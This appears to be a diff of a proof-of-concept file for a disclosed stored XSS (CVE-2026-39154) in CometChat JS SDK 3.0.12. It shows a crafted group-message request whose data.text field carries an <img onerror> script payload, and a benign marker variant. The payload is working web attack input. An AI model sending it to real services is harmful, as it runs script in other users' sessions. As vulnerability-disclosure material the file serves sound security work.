@@ -1,11 +1,34 @@
-POST /v3.0/messages
-appId: <your-app-id>   (test on an application you own only)
-Content-Type: application/json
+CVE-2026-39154 - CometChat JS SDK 3.0.12 - stored XSS
+Injection point: data.text of the /v3.0/messages endpoint (receiverType = group)
 
-{
-  "receiverType": "group",
-  "receiver": "<groupId-you-own>",
-  "category": "message",
-  "type": "text",
-  "data": { "text": "<img src=x onerror=alert(document.domain)>" }
-}
+=====================================================================
+SYNTHETIC / LOCAL ONLY. The request below is shown to document the
+injection point exactly as described in the writeup. It is NOT sent
+to any live service by this PoC. The local repro (repro.html) renders
+a stored message object through a faithful local copy of the SDK
+3.0.12 sink; it does not talk to CometChat.
+=====================================================================
+
+Original disclosed vector (crafted request, receiverType = group):
+
+    POST /v3.0/messages
+    {
+      "receiverType": "group",
+      "receiver": "<groupId>",
+      "category": "message",
+      "type": "text",
+      "data": { "text": "<img src=x onerror=alert(document.domain)>" }
+    }
+
+The vulnerable field is:  data.text
+It is stored verbatim by the platform and later rendered into the
+message list of every group member without contextual output
+encoding, so the HTML markup is parsed and its script runs.
+
+Harmless local marker used by this repro instead of alert(document.domain):
+
+    <img src=x onerror="window.__xss_fired=true; RESULT -> 'XSS-FIRED'">
+
+The injection VECTOR (an <img> whose failing src triggers onerror) is
+identical to the report; only the ACTION is changed to a benign
+in-page marker so nothing is exfiltrated.
